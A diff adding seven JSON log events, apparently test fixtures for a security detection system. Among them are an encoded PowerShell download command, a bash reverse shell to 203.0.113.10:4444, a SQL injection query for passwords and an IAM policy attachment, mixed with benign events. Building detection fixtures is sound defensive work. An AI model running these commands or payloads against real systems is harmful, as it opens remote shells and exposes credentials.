@@ -1,0 +1,7 @@
+{"Image":"C:\\Windows\\System32\\powershell.exe","CommandLine":"powershell.exe /enc eERvd25sb2FkU3RyaW5nKCdodHRwOi8vZXZpbCcp"}
+{"eventSource":"iam.amazonaws.com","eventName":"AttachUserPolicy","userIdentity":{"type":"IAMUser","userName":"deploy-bot"}}
+{"cmd":"bash -i >& /dev/tcp/203.0.113.10/4444 0>&1"}
+{"dst_ip":"10.0.0.5","dst_port":4444}
+{"dst_ip":"198.51.100.77","dst_port":4444}
+{"req_path":"/items?id=1 UNION SELECT password FROM users"}
+{"Image":"C:\\Windows\\notepad.exe","CommandLine":"notepad.exe todo.txt"}
